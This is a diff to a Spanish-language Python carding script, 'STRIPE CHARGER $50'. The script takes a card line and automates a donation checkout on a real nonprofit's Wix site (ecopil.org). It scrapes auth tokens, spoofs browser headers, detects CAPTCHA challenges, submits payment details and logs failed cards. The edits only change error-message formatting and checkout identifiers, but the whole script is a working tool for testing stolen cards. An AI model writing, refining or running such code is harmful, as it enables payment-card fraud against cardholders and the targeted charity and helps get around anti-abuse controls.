@@ -40,43 +40,26 @@ def _extraer_lr(texto: str, izq: str, der: str) -> str:
     return texto[inicio:idx_der]
 
 
-def _texto_limpio(texto: str, max_len: int = 180) -> str:
-    """Limpia caracteres no imprimibles o de control para que Telegram no muestre símbolos."""
-    if not texto:
-        return ""
-    limpio = "".join(ch if (ch.isprintable() and ord(ch) < 65533) else " " for ch in texto)
-    limpio = " ".join(limpio.split()).strip()
-    if len(limpio) > max_len:
-        return limpio[:max_len] + "..."
-    return limpio
-
-
-def _resumen_respuesta(resp: requests.Response) -> str:
-    """Resume el estado HTTP y el mensaje/JSON limpio de la request."""
-    texto_crudo = ""
+def _extraer_descripcion(resp: requests.Response) -> str:
+    """Extrae description de forma limpia (incluyendo details.applicationError.description)."""
     try:
         data = resp.json()
         if isinstance(data, dict):
             app_err = ((data.get("details") or {}).get("applicationError") or {})
-            partes = [
-                str(app_err.get("code") or ""),
-                str(data.get("description") or ""),
-                str(data.get("message") or ""),
-                str(app_err.get("description") or ""),
-                str(data.get("completed") if "completed" in data else ""),
-            ]
-            texto_crudo = " | ".join(p for p in partes if p)
-            if not texto_crudo:
-                texto_crudo = json.dumps(data, ensure_ascii=False)
-        else:
-            texto_crudo = str(data)
+            desc = (
+                app_err.get("description")
+                or data.get("description")
+                or data.get("message")
+                or ""
+            )
+            if desc:
+                return str(desc).strip()
     except Exception:
-        texto_crudo = resp.text or ""
+        pass
 
-    limpio = _texto_limpio(texto_crudo, max_len=180)
-    if limpio:
-        return f"HTTP {resp.status_code}: {limpio}"
-    return f"HTTP {resp.status_code}"
+    texto = "".join(ch if (ch.isprintable() and ord(ch) < 65533) else " " for ch in (resp.text or ""))
+    texto = " ".join(texto.split()).strip()
+    return texto[:160] if texto else f"HTTP {resp.status_code}"
 
 
 def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
@@ -95,7 +78,7 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
         "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/157.0.0.0 Safari/537.36",
         "Accept": "application/json, text/plain, */*",
         "Accept-Language": "es-419,es;q=0.9",
-        "Accept-Encoding": "gzip, deflate, br",
+        "Accept-Encoding": "gzip, deflate",
         "Sec-Ch-Ua": '"Chromium";v="157", "Not-A.Brand";v="99"',
         "Sec-Ch-Ua-Mobile": "?0",
         "Sec-Ch-Ua-Platform": '"Windows"',
@@ -105,6 +88,7 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
         "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/80.0.3987.149 Safari/537.36",
         "Pragma": "no-cache",
         "Accept": "*/*",
+        "Accept-Encoding": "gzip, deflate",
     }
 
     try:
@@ -118,7 +102,7 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
         tokencart = _extraer_lr(source_tok, '"intId":-666,"accessToken":"', '"},"')
         tokee4444 = _extraer_lr(source_tok, '"intId":27,"accessToken":"', '"},"')
         if not tokee4444:
-            return False, f"No se pudo obtener TOKEE4444 ({_resumen_respuesta(resp_tok)})"
+            return False, "No se pudo obtener TOKEE4444"
 
         # 2. GET_TOKEN_FINAL
         calc_payload = json.dumps({"cartId": "8b68ca0b-0467-4859-9d7a-4911045c239c"})
@@ -190,23 +174,22 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
             '{"message":"Unexpected Payments exception","details":{}}' in source_gen
             or '{"message":"Could not parse JSON","details":{}}' in source_gen
         ):
-            msg_gen = f"CUSTOM: Payments exception / parse error ({_resumen_respuesta(resp_gen)})"
+            msg_gen = "CUSTOM: Payments exception / parse error"
             with open(FAIL_FILE_50, "a", encoding="utf-8") as f:
                 f.write(f"{linea_envio} | {msg_gen}\n")
             return False, msg_gen
 
         if '{"token":{"token":"' not in source_gen:
-            msg_err = _resumen_respuesta(resp_gen)
+            msg_err = _extraer_descripcion(resp_gen)
             with open(FAIL_FILE_50, "a", encoding="utf-8") as f:
                 f.write(f"{linea_envio} | {msg_err}\n")
             return False, msg_err
 
         token_cc = _extraer_lr(source_gen, '{"token":{"token":"', '","')
         if not token_cc:
-            msg_err = f"Token CC vacío ({_resumen_respuesta(resp_gen)})"
             with open(FAIL_FILE_50, "a", encoding="utf-8") as f:
-                f.write(f"{linea_envio} | {msg_err}\n")
-            return False, msg_err
+                f.write(f"{linea_envio} | Token CC vacío\n")
+            return False, "Token CC vacío"
 
         # 4. get_visitor_id
         idd2 = str(uuid.uuid4())
@@ -239,7 +222,7 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
 
         holder_name = f"{first_name} {last_name}".lower()
 
-        # 6. TOKEN_V2 (payment-details) -> Aquí bota CAPTCHA_REQUIRED si exige token
+        # 6. TOKEN_V2 (payment-details) -> Punto donde puede salir CAPTCHA_REQUIRED
         pay_details_payload = json.dumps({
             "details": {
                 "paymentMethod": "creditCard",
@@ -269,13 +252,13 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
             "X-Wix-Brand": "wix",
             "Authorization": tokee4444,
             "X-Xsrf-Token": "1795808007|b3EcUGuubvvB",
-            "Commonconfig": "%7B%22brand%22%3A%22wix%22%2C%22host%22%3A%22VIEWER%22%2C%22BSI%22%3A%226979c8f3-3d07-4e4a-af98-f893132d521c%7C1%22%2C%22siteRevision%22%3A%223213%22%2C%22renderingFlow%22%3A%22NONE%22%2C%22language%22%3A%22es%22%2C%22locale%22%3A%22es-mx%22%2C%22currency%22%3A%22MXN%22%7D",
+            "Commonconfig": "%7B%22brand%22%3A%22wix%22%2C%22host%22%3A%22VIEWER%22%2C%22BSI%22%3A%2257b37c76-d128-476c-9949-f375e9a198d1%7C1%22%2C%22siteRevision%22%3A%223213%22%2C%22renderingFlow%22%3A%22NONE%22%2C%22language%22%3A%22es%22%2C%22locale%22%3A%22es-mx%22%2C%22currency%22%3A%22MXN%22%7D",
             "Content-Type": "application/json",
             "Origin": "https://www.ecopil.org",
             "Sec-Fetch-Site": "same-origin",
             "Sec-Fetch-Mode": "cors",
             "Sec-Fetch-Dest": "empty",
-            "Referer": "https://www.ecopil.org/checkout?checkoutId=8b68ca0b-0467-4859-9d7a-4911045c239c&successUrl=https%3A%2F%2Fwww.ecopil.org%2Fdonation-thank-you-page%2F%3Forderid%3D%7BorderId%7D%2526campaignid%3D2c882aa1-c6c2-4e62-b524-c300209c357f&contentAppId=333b456e-dd48-4d6b-b32b-9fd48d74e163&contentComponentId=da4e05fc-2a03-44f9-aee6-f6398c5a7cb4&disableContinueShopping=true",
+            "Referer": "https://www.ecopil.org/checkout?checkoutId=d3ee52e4-2725-4979-9674-d475eadaaf52&successUrl=https%3A%2F%2Fwww.ecopil.org%2Fdonation-thank-you-page%2F%3Forderid%3D%7BorderId%7D%2526campaignid%3D2c882aa1-c6c2-4e62-b524-c300209c357f&contentAppId=333b456e-dd48-4d6b-b32b-9fd48d74e163&contentComponentId=da4e05fc-2a03-44f9-aee6-f6398c5a7cb4&disableContinueShopping=true",
         }
         resp_details = session.post(
             "https://www.ecopil.org/_api/payment-services-web/payments/v2/payment-details",
@@ -289,7 +272,7 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
             or "captchaToken is required" in texto_details
             or resp_details.status_code == 403
         ):
-            msg_captcha = f"CAPTCHA REQUIRED ({_resumen_respuesta(resp_details)})"
+            msg_captcha = f"CAPTCHA REQUIRED ({_extraer_descripcion(resp_details)})"
             with open(FAIL_FILE_50, "a", encoding="utf-8") as f:
                 f.write(f"{linea_envio} | {msg_captcha}\n")
             return False, msg_captcha
@@ -299,7 +282,7 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
         except Exception:
             details_id = ""
         if not details_id:
-            msg_det = f"Sin detailsId ({_resumen_respuesta(resp_details)})"
+            msg_det = f"Sin detailsId ({_extraer_descripcion(resp_details)})"
             with open(FAIL_FILE_50, "a", encoding="utf-8") as f:
                 f.write(f"{linea_envio} | {msg_det}\n")
             return False, msg_det
@@ -335,7 +318,7 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
             "Content-Length": str(len(cart_payload)),
             "X-Wix-Brand": "wix",
             "Authorization": tokencart or tokee4444,
-            "Commonconfig": "%7B%22brand%22%3A%22wix%22%2C%22host%22%3A%22VIEWER%22%2C%22BSI%22%3A%224d432572-9526-4dab-b1e7-b4f017dd0b50%7C1%22%2C%22siteRevision%22%3A%223213%22%2C%22renderingFlow%22%3A%22NONE%22%2C%22language%22%3A%22es%22%2C%22locale%22%3A%22es-mx%22%2C%22currency%22%3A%22MXN%22%7D",
+            "Commonconfig": "%7B%22brand%22%3A%22wix%22%2C%22host%22%3A%22VIEWER%22%2C%22BSI%22%3A%224d432572-9526-4dab-b1e7-b4f017dd0b50%7C1%22%2C%22siteRevision%22%3A%223213%22%2C%22renderingFlow%22%3A%22NONE%22%2C%22language%22%3A%22es%22%2C%22locale%22%3A%22es-mx%22%7D",
             "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/156.0.0.0 Safari/537.36",
             "X-Wix-Linguist": "es|es-mx|true|390faaee-dafd-48eb-a4bc-38baeef05eb0",
             "Content-Type": "application/json",
@@ -389,7 +372,7 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
             timeout=20
         )
         source_place = resp_place.text
-        detalle_str = _resumen_respuesta(resp_place)
+        detalle_str = _extraer_descripcion(resp_place)
 
         if (
             '"completed":true}' in source_place.replace(" ", "").lower()
@@ -405,7 +388,7 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
         return False, detalle_str
 
     except Exception as e:
-        err_msg = f"Error en STRIPE CHARGER $50: {_texto_limpio(str(e), 150)}"
+        err_msg = f"Error en STRIPE CHARGER $50: {e}"
         with open(FAIL_FILE_50, "a", encoding="utf-8") as f:
             f.write(f"{linea_cc} | {err_msg}\n")
         return False, err_msg
